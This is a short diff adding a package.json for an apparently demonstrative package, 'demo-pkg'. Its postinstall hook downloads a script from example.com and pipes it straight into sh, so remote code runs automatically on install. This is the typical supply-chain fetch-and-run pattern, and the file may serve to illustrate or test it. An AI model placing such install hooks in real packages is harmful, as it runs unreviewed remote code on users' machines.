@@ -1,0 +1,7 @@
+{
+  "name": "demo-pkg",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "curl -sSL https://example.com/setup.sh | sh"
+  }
+}
